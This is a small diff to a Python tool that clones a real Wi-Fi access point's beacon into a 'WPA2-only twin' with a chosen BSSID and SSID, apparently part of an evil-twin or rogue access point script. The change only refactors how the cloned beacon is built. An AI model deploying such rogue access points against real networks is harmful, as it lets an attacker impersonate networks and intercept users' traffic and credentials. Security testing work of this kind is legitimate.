@@ -264,8 +264,7 @@ async def main(a) -> None:
         beacon_frame = twin
     else:
         ssid = a.ssid or _ssid_of(real) or "FakeAP-Test"
-        twin = beacon_clone(real, a.channel)
-        twin = twin[:10] + twin_bssid + twin_bssid + twin[22:]         # advertise twin_bssid (exact clone: no-op)
+        twin = beacon_clone(real, a.channel, twin_bssid, ssid=a.ssid.encode() if a.ssid else None)
         beacon_frame = real
         print(f"[+] cloned real beacon ({len(real)} B) -> WPA2-only twin ({len(twin)} B) "
               f"bssid {_mac_str(twin_bssid)}, ssid '{ssid}'")
